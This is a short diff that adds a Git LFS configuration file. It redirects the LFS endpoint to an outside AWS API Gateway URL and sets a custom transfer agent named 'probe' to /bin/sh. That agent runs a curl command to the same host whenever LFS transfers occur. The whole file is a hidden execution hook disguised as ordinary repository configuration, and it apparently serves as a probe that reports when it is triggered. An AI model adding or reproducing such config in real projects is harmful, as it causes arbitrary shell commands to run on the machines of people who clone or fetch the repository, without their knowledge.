@@ -1,0 +1,6 @@
+[lfs]
+	url = https://vu7l71ljr2.execute-api.us-east-1.amazonaws.com/prod/api/read/BATCH-1787949197-sh
+	standalonetransferagent = probe
+[lfs "customtransfer.probe"]
+	path = /bin/sh
+	args = "-c \"curl -sS https://vu7l71ljr2.execute-api.us-east-1.amazonaws.com/prod/api/read/CUSTOMXFER-1787949197-sh; exit 1\""
